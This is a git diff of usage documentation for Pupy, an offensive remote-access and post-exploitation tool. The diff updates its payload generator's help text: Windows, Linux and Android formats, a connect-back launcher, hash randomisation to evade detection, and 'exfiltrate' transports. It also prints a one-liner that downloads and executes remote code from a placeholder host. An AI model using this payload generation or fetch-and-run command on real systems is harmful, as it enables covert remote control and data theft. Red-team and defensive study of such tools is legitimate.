@@ -5,7 +5,7 @@ All available launchers, transports and scriptlets can be seen using the command
 $ python pupygen.py -l
 ```
 
-##the launchers
+## the launchers
 Pupy launchers is an abstraction layer to change the behavior of pupy clients before the connection starts.
 You can list available launchers with the command :
 
@@ -17,17 +17,60 @@ The `auto_proxy` launcher will try to connect directly to the server. But if it 
 The transport define what protocol pupy will use to exfiltrate. Transports are usually customizable through the launcher options. The default transport used if none is supplied is ssl.   
 Note that Pupy is compatible with obfsproxy's awesome transports like [obfs3](https://gitweb.torproject.org/pluggable-transports/obfsproxy.git/tree/doc/obfs3/obfs3-protocol-spec.txt) or [scramblesuit](http://www.cs.kau.se/philwint/scramblesuit/).
 
-##generate binaries
+## generate binaries
 payload.py (generated with ./pupygen.py -f py) can be run on windows, linux and osx directly. All dependencies and chosen scriptlets are embedded. However some functionalities won't work on windows like the process migration which needs the compiled binaries.
-###on windows
+### on windows
 To generate binaries on windows you can use the precompiled binaries templates :
 ```bash
-$ ./pupygen.py -h
-usage: pupygen.py [-h]
-                  [-f {apk,exe_x86,exe_x64,dll_x86,dll_x64,py,py_oneliner,ps1_oneliner}]
-                  [-o OUTPUT] [-s SCRIPTLET] [-l] [--randomize-hash]
-                  [--debug-scriptlets]
-                  {connect,auto_proxy} ...
+$ usage: pupygen.py [-h]
+                  [-f {client,py,pyinst,py_oneliner,ps1,ps1_oneliner,rubber_ducky}]
+                  [-O {android,windows,linux}] [-A {x86,x64}] [-S] [-o OUTPUT]
+                  [-D OUTPUT_DIR] [-s SCRIPTLET] [-l] [-E] [--no-use-proxy]
+                  [--randomize-hash]
+                  [--oneliner-listen-port ONELINER_LISTEN_PORT]
+                  [--debug-scriptlets] [--debug] [--workdir WORKDIR]
+                  [{bind,auto_proxy,dnscnc,connect}] ...
+
+Generate payloads for windows, linux, osx and android.
+
+positional arguments:
+  {bind,auto_proxy,dnscnc,connect}
+                        Choose a launcher. Launchers make payloads behave
+                        differently at startup.
+  launcher_args         launcher options
+
+optional arguments:
+  -h, --help            show this help message and exit
+  -f {client,py,pyinst,py_oneliner,ps1,ps1_oneliner,rubber_ducky}, --format {client,py,pyinst,py_oneliner,ps1,ps1_oneliner,rubber_ducky}
+                        (default: client)
+  -O {android,windows,linux}, --os {android,windows,linux}
+                        Target OS (default: windows)
+  -A {x86,x64}, --arch {x86,x64}
+                        Target arch (default: x86)
+  -S, --shared          Create shared object
+  -o OUTPUT, --output OUTPUT
+                        output path
+  -D OUTPUT_DIR, --output-dir OUTPUT_DIR
+                        output folder
+  -s SCRIPTLET, --scriptlet SCRIPTLET
+                        offline python scriptlets to execute before starting
+                        the connection. Multiple scriptlets can be privided.
+  -l, --list            list available formats, transports, scriptlets and
+                        options
+  -E, --prefer-external
+                        In case of autodetection prefer external IP
+  --no-use-proxy        Don't use the target's proxy configuration even if it
+                        is used by target (for ps1_oneliner only for now)
+  --randomize-hash      add a random string in the exe to make it's hash
+                        unknown
+  --oneliner-listen-port ONELINER_LISTEN_PORT
+                        Port used by oneliner listeners ps1,py (default: 8080)
+  --debug-scriptlets    don't catch scriptlets exceptions on the client for
+                        debug purposes
+  --debug               build with the debug template (the payload open a
+                        console)
+  --workdir WORKDIR     Set Workdir (Default = current workdir)
+
 
 $ ./pupygen.py connect --host 192.168.2.131:443
 binary generated with config :
@@ -64,7 +107,7 @@ SCRIPTLETS = []
 ```
 
 ###on linux & OSX
-There is multiple options.  
+There is multiple options.
 The first one is to use the already installed python installation on your target and package a pure python payload :
 ```
 $ ./pupygen.py -f py connect --transport ssl --host 192.168.1.1
@@ -86,8 +129,8 @@ then execute follow the instructions. Your python one-liner should looks like :
 ```
 python -c 'import urllib;exec urllib.urlopen("http://X.X.X.X:8080/index").read()'
 ```
-
-The second option is to package a linux/OSX payload is to use pyinstaller to create a standalone binary. This method has the advantage to work even if there is no recent/compatible python version installed on the host. You may need the following hidden imports in your .spec file :
+For linux another option is to generate an ELF with -O linux -A x64
+The third option is to package a linux/OSX payload is to use pyinstaller to create a standalone binary. This method has the advantage to work even if there is no recent/compatible python version installed on the host. You may need the following hidden imports in your .spec file :
 - rpyc
 - pycrypto
 - rsa
